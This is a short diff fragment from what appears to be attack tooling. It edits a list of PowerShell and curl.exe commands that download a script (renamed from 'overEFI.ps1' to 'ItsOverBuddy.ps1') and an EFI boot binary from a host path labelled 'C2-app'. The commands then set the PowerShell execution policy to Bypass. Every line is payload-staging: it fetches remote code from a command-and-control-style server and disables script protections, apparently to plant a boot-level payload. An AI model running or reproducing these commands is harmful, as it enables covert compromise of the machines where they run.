@@ -38,7 +38,7 @@ iwr "http://172.16.50.169:8080/C2-app/PS1-er/EFI/boot_hello_text.efi" -o boot_he
 Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser -Force
 
     curl.exe:
-curl.exe -fL "http://172.16.50.169:8080/C2-app/PS1-er/EFI/overEFI.ps1" -o overEFI.ps1;
+curl.exe -fL "http://172.16.50.169:8080/C2-app/PS1-er/EFI/ItsOverBuddy.ps1" -o ItsOverBuddy.ps1;
 curl.exe -fL "http://172.16.50.169:8080/C2-app/PS1-er/EFI/boot_hello_text.efi" -o boot_hello_text.efi;
 Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser -Force
 
